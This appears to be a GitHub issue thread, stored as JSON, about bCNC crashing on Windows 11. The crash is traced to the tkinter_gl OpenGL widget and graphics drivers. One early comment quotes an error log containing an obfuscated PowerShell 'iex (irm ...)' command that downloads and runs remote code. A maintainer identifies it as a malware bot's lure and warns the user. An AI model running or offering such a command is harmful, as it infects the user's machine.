@@ -1,0 +1,184 @@
+{
+ "url": "https://github.com/vlachoudis/bCNC/issues/2036",
+ "repo": "vlachoudis/bCNC",
+ "number": 2036,
+ "title": "Crashes on load",
+ "state": "open",
+ "author": "andrewerrington",
+ "assoc": "NONE",
+ "created": "2026-12-09",
+ "updated": "2026-12-11",
+ "labels": [
+  {
+   "name": "bug",
+   "by": "Harvie"
+  },
+  {
+   "name": "OS Windows",
+   "by": "Harvie"
+  }
+ ],
+ "assignees": [],
+ "body": "Hi,\n\nI just tried installing bCNC 1.0.3 using pip on Windows 11. When I start it it shows the window, with grey background, a bit of the toolbar, the Command: entry box, and three indicator panels bottom right.\n\nHere's the end of the installation report. One warning, no errors:\n\n```\nInstalling collected packages: bCNC\n  WARNING: The script bCNC.exe is installed in 'C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Scripts' which is not on PATH.\n  Consider adding this directory to PATH or, if you prefer to suppress this warning, use --no-warn-script-location.\nSuccessfully installed bCNC-1.0.3\n\n```\n\nNo errors on execution:\n\n```\nC:\\Users\\User>python -m bCNC\n================================================================================\nWARNING: bCNC was recently ported to only support\npython3.8 and newer. OpenGL support is now mandatory.\nMost things seem to work reasonably well.\nPlease report any issues to: https://github.com/vlachoudis/bCNC/issues\n================================================================================\nnew-config bCNC <configparser.ConfigParser object at 0x000001A3AEAC3380>\n================================ OpenGL ========================================\nOpenGL version : 4.6.0 - Build 27.20.100.9416\nOpenGL renderer: Intel(R) UHD Graphics 620\nGLSL version   : 4.60 - Build 27.20.100.9416\nProfile mask   : 2\nRunning GLSL   : 1.20\n================================================================================\n```\n\nThe window stays visible for about 8 seconds, then exits.\n\n<img width=\"906\" height=\"687\" alt=\"image\" src=\"https://github.com/user-attachments/assets/5d56726e-d6a1-4ff8-96cd-0cb8bc27f3da\" />\n\nI've tried this on two Win 11 laptops with the same result.",
+ "comments": [
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-09",
+   "body": "Thanks. I just tried it, but this command can't execute.\n```\n\nirm :\n\n    Fortinet Secure DNS Service Portal\n\n        Web Page Blocked!\n        You have tried to access a web page which belongs to a category that is blocked.\n\nAt line:1 char:6\n+ iex (irm (\"w{0}nsys.{1}bs\" -f \"i\",\"s\"))\n+      ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~\n    + CategoryInfo          : InvalidOperation: (System.Net.HttpWebRequest:HttpWebRequest) [Invoke-RestMethod], WebExc\n   eption\n    + FullyQualifiedErrorId : WebCmdletWebResponseException,Microsoft.PowerShell.Commands.InvokeRestMethodCommand\n```\n\nI do have an admin account on this laptop, but this might be blocked elsewhere. Comments/suggestions welcome."
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-09",
+   "body": "@andrewerrington don't do that!!! it's a comment by malware bot trying to infect your PC. i am reporting it to github admins. please make sure you haven't got infected. also please don't execute random commands from internet mindlessly. cannot stress this enough!\n\ni am not sure if you're behind fortinet gateway, but the message might not even be real. maybe it just pretends it was blocked while the malware is still active."
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-09",
+   "body": "Thanks for the detailed report, the OpenGL info helps a lot.\n\nWhen bCNC just disappears without any error message, it usually means Python itself crashed, not bCNC's Python code (that would print an error). We don't know the exact cause yet, but the most likely suspect is the graphics driver. The new bCNC versions always use OpenGL to draw the 3D view, so they talk to your graphics driver a lot more than older versions did. Your Intel driver (`27.20.100.9416`) is from 2021, and old Intel OpenGL drivers are known to be buggy.\n\nCould you please try these steps and tell us the results?\n\n**1. Get a crash report.** Python has a built-in option that prints where it crashed. Run bCNC like this from the command prompt:\n\n```\npython -X faulthandler -m bCNC\n```\n\nWait until it closes, then copy **everything** it printed and paste it here. The most important line starts with `Windows fatal exception: code 0x...`. It tells us what kind of crash it was.\n\n**2. Does it depend on what you do?** Does it close after ~8 seconds even if you don't touch anything? Does it close sooner if you click something (e.g. open a file)?\n\n**3. Update the graphics driver.** Get the latest driver for \"Intel UHD Graphics 620\" from Intel's website (Intel Driver & Support Assistant), or from your laptop maker's website. Then try bCNC again.\n\n**4. Tell us your Python.** Output of `python --version` and where you got Python from (python.org installer, the new Python install manager, Microsoft Store...).\n\nThere is a similar report in #2033 (bCNC closes without any error on Windows), so your answers may help both issues.\n"
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "Eek. Well, I need to check with IT, but it looks ok. Thanks for pointing it out.\n\nHere's the first error report:\n\n```\nC:\\Users\\User>python -X faulthandler -m bCNC\n================================================================================\nWARNING: bCNC was recently ported to only support\npython3.8 and newer. OpenGL support is now mandatory.\nMost things seem to work reasonably well.\nPlease report any issues to: https://github.com/vlachoudis/bCNC/issues\n================================================================================\nnew-config bCNC <configparser.ConfigParser object at 0x000001EFBD333380>\n================================ OpenGL ========================================\nOpenGL version : 4.6.0 - Build 27.20.100.9416\nOpenGL renderer: Intel(R) UHD Graphics 620\nGLSL version   : 4.60 - Build 27.20.100.9416\nProfile mask   : 2\nRunning GLSL   : 1.20\n================================================================================\nWindows fatal exception: access violation\n\nCurrent thread 0x00008e1c (most recent call first):\n  File \"C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\tkinter\\__init__.py\", line 1499 in update_idletasks\n  File \"C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\site-packages\\bCNC\\lib\\tkExtra.py\", line 3298 in set\n  File \"C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\site-packages\\bCNC\\CNCCanvas.py\", line 5036 in createCanvasToolbar\n  File \"C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\site-packages\\bCNC\\CNCCanvas.py\", line 4486 in __init__\n  File \"C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\site-packages\\bCNC\\bmain.py\", line 215 in __init__\n  File \"C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\site-packages\\bCNC\\__main__.py\", line 207 in _main\n  File \"C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\site-packages\\bCNC\\__main__.py\", line 78 in main\n  File \"C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\site-packages\\bCNC\\__main__.py\", line 285 in <module>\n  File \"<frozen runpy>\", line 88 in _run_code\n  File \"<frozen runpy>\", line 203 in _run_module_as_main\n\nCurrent thread's C stack trace (most recent call first):\n  <cannot get C stack on this system>\n```\n\nSecond issue: No. I can't really do anything as I have only a few elements of the GUI. Clicking on anything doesn't do anything, and it crashes after about 8 seconds still.\n\nThird issue: Ok, I'll check to see if there is a later video driver, although this PC is generally up to date.\n\nFourth issue: I installed Python from the Microsoft store. \n```\nC:\\Users\\User>python --version\nPython 3.14.7\n\n```"
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "My video driver is from 2021, but it's the latest one Microsoft have. I'll check elsewhere for a later one. Thanks."
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-10",
+   "body": "do you by any chance have access to agentic AI that could try to auto-debug this for you?"
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-10",
+   "body": "Thanks, that crash report is very helpful!\n\n**What it tells us:** bCNC's OpenGL setup works. Your OpenGL version gets printed and the shaders compile. The crash comes a moment later, when the 3D view is placed in the window and drawn on screen for the first time. It's an \"access violation\" inside native code (the OpenGL window component, `tkinter_gl`, or the Intel graphics driver), not in bCNC's Python code. The combobox line in the trace is just where that first drawing happens to start.\n\nTo find out which component is at fault, could you please try these steps:\n\n**1. Test the OpenGL component without bCNC.** Save this as `gltest.py` and run `python -X faulthandler gltest.py`:\n\n```python\nimport tkinter as tk\nfrom tkinter_gl import GLCanvas\n\nroot = tk.Tk()\nc = GLCanvas(root)\nc.pack(fill=\"both\", expand=True)\nroot.update()\nprint(\"ok\", c.gl_version())\nroot.mainloop()\n```\n\nDoes a window open and print `ok ...`, or does it crash like bCNC? If it crashes, the problem is in `tkinter_gl` or the driver, and we'll report it there.\n\n**2. Tell us the version** printed by `pip show tkinter_gl`.\n\n**3. Try Python from python.org instead of the Microsoft Store.** The Store version of Python sometimes behaves differently. Please install Python 3.13 from https://www.python.org/downloads/windows/, then run `py -3.13 -m pip install bCNC` and `py -3.13 -X faulthandler -m bCNC`. Please also run the test from step 1 with it.\n\n**4. Driver:** Windows Update often offers only an old driver. Intel has much newer drivers for UHD Graphics 620 (version 31.0.101.x) on its website. You can get them with the Intel Driver & Support Assistant: https://www.intel.com/content/www/us/en/support/detect.html. Some laptop makers block the Intel driver. If that happens, check your laptop maker's support page.\n\nPlease paste the output of each step here. Thank you!\n"
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-10",
+   "body": "also what tkinter version you have? latest git master logs it:\n\n<img width=\"663\" height=\"425\" alt=\"image\" src=\"https://github.com/user-attachments/assets/79f16215-f6cd-4d2b-8f30-9f41032fd0a6\" />"
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "Ok. Test number 1, running gltest.py crashes\n\n```\nC:\\Users\\User>python -X faulthandler gltest.py\nWindows fatal exception: access violation\n\nCurrent thread 0x000014f4 (most recent call first):\n  File \"C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\tkinter\\__init__.py\", line 1493 in update\n  File \"C:\\Users\\User\\gltest.py\", line 7 in <module>\n\nCurrent thread's C stack trace (most recent call first):\n  <cannot get C stack on this system>\n\n```\n\nBasically, a window  is created, with a grey square, then the window approximately doubles in size, the new portion is black and the original portion still grey. After about 8 seconds it disappears, much like the bCNC window.\n\n2:\n\n```\nC:\\Users\\User>python -m pip show tkinter_gl\nName: tkinter-gl\nVersion: 1.1\nSummary: A base class for GL rendering surfaces in tkinter.\nHome-page: https://github.com/3-manifolds/tkinter_gl\nAuthor:\nAuthor-email: Marc Culler <culler@users.noreply.github.com>, \"Nathan M. Dunfield\" <nathan@dunfield.info>, Matthias Görner <enischte@gmail.com>\nLicense-Expression: GPL-2.0-or-later\nLocation: C:\\Users\\User\\AppData\\Local\\Python\\pythoncore-3.14-64\\Lib\\site-packages\nRequires:\nRequired-by: bCNC\n\n```\n\n3: I'm not going to re-install Python at this stage as the store version is probably a very common condition, and bCNC should work with it. I may do it later to help with diagnosis if required.\n\n4: Doing it now"
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "Intel do not offer me an update for my video driver. I have version 27.20.100.9416 from 2021-03-24."
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "HP offers an updated video driver. I now have version 31.0.101.2130 from 13/08/2024.\n\nUnfortunately bCNC still won't run."
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-10",
+   "body": "This comment: https://github.com/vlachoudis/bCNC/issues/2033#issuecomment-7553215788\n\nhas instructions on how to install dlls for software OpenGL rendering, can you please try if that helps? it should avoid the GPU driver completely, so we can rule that out."
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-10",
+   "body": "You can tell you sucesfully run software rendering, when bCNC logs \"llvmpipe\" (or something else than your GPU) during start."
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "I have copilot, so I'm asking it to debug on this laptop."
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "The first thing it suggests is to install Python 3.12 in a separate environment so as not to disturb the Python environment I already have."
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "Unfortunately, no change:\n\n```\n(bcnc-test) C:\\Users\\User>python -X faulthandler -m bCNC\n================================================================================\nWARNING: bCNC was recently ported to only support\npython3.8 and newer. OpenGL support is now mandatory.\nMost things seem to work reasonably well.\nPlease report any issues to: https://github.com/vlachoudis/bCNC/issues\n================================================================================\nnew-config bCNC <configparser.ConfigParser object at 0x0000012FFFA2DA90>\n================================ OpenGL ========================================\nOpenGL version : 4.6.0 - Build 31.0.101.2130\nOpenGL renderer: Intel(R) UHD Graphics 620\nGLSL version   : 4.60 - Build 31.0.101.2130\nProfile mask   : 2\nRunning GLSL   : 1.20\n================================================================================\nWindows fatal exception: access violation\n\nCurrent thread 0x0000114c (most recent call first):\n  File \"C:\\Users\\User\\AppData\\Local\\Programs\\Python\\Python312\\Lib\\tkinter\\__init__.py\", line 1379 in update_idletasks\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\lib\\tkExtra.py\", line 3298 in set\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\CNCCanvas.py\", line 5036 in createCanvasToolbar\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\CNCCanvas.py\", line 4486 in __init__\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\bmain.py\", line 215 in __init__\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\__main__.py\", line 207 in _main\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\__main__.py\", line 78 in main\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\__main__.py\", line 285 in <module>\n  File \"<frozen runpy>\", line 88 in _run_code\n  File \"<frozen runpy>\", line 198 in _run_module_as_main\n```"
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-10",
+   "body": "> OpenGL renderer: Intel(R) UHD Graphics 620\n\nthis means you are still running HW rendering\n\nyou can try asking copilot to run the python in SW rendering mode. on linux it is very easy to switch to SW rendering, unfortunately on windows you need to install those DLLs to python instalation folder, i guess copilot can help you figure that out."
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "Ok. Copilot suggested that the fault is related to this:\n\n> self._text.update_idletasks()\n\nSpecifically,\n```\nThis forces Tkinter to process pending GUI updates while bCNC is still constructing its interface.\nMy suspicion is that processing those updates prematurely triggers the access violation.\n```\nI commented out line 3298 in tkExtra.py this allowed a little more of the GUI to be rendered before crashing again.\n\n<img width=\"903\" height=\"687\" alt=\"image\" src=\"https://github.com/user-attachments/assets/07c5456e-d3b0-4a71-a2ea-c07308c4644c\" />\n\n```\n(bcnc-test) C:\\Users\\User>python -X faulthandler -m bCNC\n================================================================================\nWARNING: bCNC was recently ported to only support\npython3.8 and newer. OpenGL support is now mandatory.\nMost things seem to work reasonably well.\nPlease report any issues to: https://github.com/vlachoudis/bCNC/issues\n================================================================================\nnew-config bCNC <configparser.ConfigParser object at 0x00000256F3C7DA90>\n================================ OpenGL ========================================\nOpenGL version : 4.6.0 - Build 31.0.101.2130\nOpenGL renderer: Intel(R) UHD Graphics 620\nGLSL version   : 4.60 - Build 31.0.101.2130\nProfile mask   : 2\nRunning GLSL   : 1.20\n================================================================================\nNot Loading 6 axis displays\nNot Loading 6 axis displays\nWindows fatal exception: access violation\n\nThread 0x00001124 (most recent call first):\n  File \"C:\\Users\\User\\AppData\\Local\\Programs\\Python\\Python312\\Lib\\selectors.py\", line 314 in _select\n  File \"C:\\Users\\User\\AppData\\Local\\Programs\\Python\\Python312\\Lib\\selectors.py\", line 323 in select\n  File \"C:\\Users\\User\\AppData\\Local\\Programs\\Python\\Python312\\Lib\\socketserver.py\", line 235 in serve_forever\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\Pendant.py\", line 320 in _server\n  File \"C:\\Users\\User\\AppData\\Local\\Programs\\Python\\Python312\\Lib\\threading.py\", line 1012 in run\n  File \"C:\\Users\\User\\AppData\\Local\\Programs\\Python\\Python312\\Lib\\threading.py\", line 1075 in _bootstrap_inner\n  File \"C:\\Users\\User\\AppData\\Local\\Programs\\Python\\Python312\\Lib\\threading.py\", line 1032 in _bootstrap\n\nCurrent thread 0x00004910 (most recent call first):\n  File \"C:\\Users\\User\\AppData\\Local\\Programs\\Python\\Python312\\Lib\\tkinter\\__init__.py\", line 744 in wait_window\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\Updates.py\", line 156 in __init__\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\bmain.py\", line 677 in checkUpdates\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\__main__.py\", line 252 in _main\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\__main__.py\", line 78 in main\n  File \"C:\\Users\\User\\bcnc-test\\Lib\\site-packages\\bCNC\\__main__.py\", line 285 in <module>\n  File \"<frozen runpy>\", line 88 in _run_code\n  File \"<frozen runpy>\", line 198 in _run_module_as_main\n```"
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-10",
+   "body": "> This forces Tkinter to process pending GUI updates while bCNC is still constructing its interface.\n> My suspicion is that processing those updates prematurely triggers the access violation.\n\ni really doubt it, since your setup failed even on very simple \"gltest.py\" script. no need to debug bCNC, focus on why even basic 5 line script fails, once it gets fixed, bCNC will likely start working again.\n\n\nor just switch to SW rendering, which will likely solve the issue for you instantly. only downside will be slightly slower bCNC."
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "Copilot is convinced it's TkGL."
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-10",
+   "body": "Ok. I think it crashes with software rendering too. Copilot suggests this test program:\n\n```\nimport tkinter as tk\nfrom tkinter_gl import GLCanvas\n\nroot = tk.Tk()\ncanvas = GLCanvas(root)\ncanvas.destroy()\n```\n\nI saved it as tktest.py, but I am running in a new virtual env created by copilot's suggestions.\n\n```\nC:\\Users\\User>python -X faulthandler tktest.py\nWindows fatal exception: access violation\n\nCurrent thread 0x00001edc (most recent call first):\n  File \"C:\\Users\\User\\AppData\\Local\\Programs\\Python\\Python312\\Lib\\tkinter\\__init__.py\", line 2669 in destroy\n  File \"C:\\Users\\User\\tktest.py\", line 6 in <module>\n```\n\nCopilot concludes:\n\n> This establishes that:\n> \n> GLCanvas can be created.\n> Destroying it immediately triggers a native access violation.\n> The crash does not require mainloop().\n> The problem can be reproduced independently of bCNC.\n> \n> Combined with the earlier Event Viewer report identifying Tkgl121t.dll, we have strong evidence of a native TkGL widget-destruction defect or compatibility problem.\n\nWhether we believe copilot is an exercise for the reader."
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-11",
+   "body": "> Combined with the earlier Event Viewer report identifying Tkgl121t.dll, we have strong evidence of a native TkGL widget-destruction defect or compatibility problem.\n\n\nyes, this is more likely. TkGL is relatively new library and i beleive bCNC is one of the first applications to use it.\n\nmight be interesting if you can make copilot rebuild tkgl from sources and find the bug directly in it, so the upstream authors doesnt have to guess what might be the problems and have debug data directly from your system."
+  },
+  {
+   "author": "andrewerrington",
+   "assoc": "NONE",
+   "date": "2026-12-11",
+   "body": "I can't do any more right now, sorry. I was hoping that the recent update would fix the problems I was having with incompatible numpy versions, which it sort of has, but now it doesn't work for different reasons."
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-11",
+   "body": "> I was hoping that the recent update would fix the problems\n\ni understand your frustration. there were huge improvements in bCNC lately (and more are coming) and the TkGL library was only way to push development forward, since it's pretty much only way to allow proper fast 3D view in Tkinter. bCNC is moving to new era with many modern features that were not available year ago.\n\nUnfortunately i am not able to reproduce your issue on any of 3 machines i am using to test it, it just seems to work OK. That said, i really want to have this fixed, but i don't know how to debug it without your assistance. So if you later have bit more time again, please try to continue the debuging if you can. You've already been very helpful with narrowing down the minimal script to reproduce the crash. Any any extra information that will help to solve this in TkGL will greatly help bCNC project to provide stable experience for all users."
+  },
+  {
+   "author": "Harvie",
+   "assoc": "COLLABORATOR",
+   "date": "2026-12-11",
+   "body": "In the neighboring issue, i've written simple explanation on how to get the SW rendering working without modifying your python: https://github.com/vlachoudis/bCNC/issues/2033#issuecomment-7622271534"
+  }
+ ],
+ "comment_count": 25,
+ "prs": [],
+ "claims": [],
+ "commits": [],
+ "forks": [],
+ "errors": [],
+ "reviews": [],
+ "review_comments": [],
+ "read_at": "2026-12-12T02:41Z"
+}
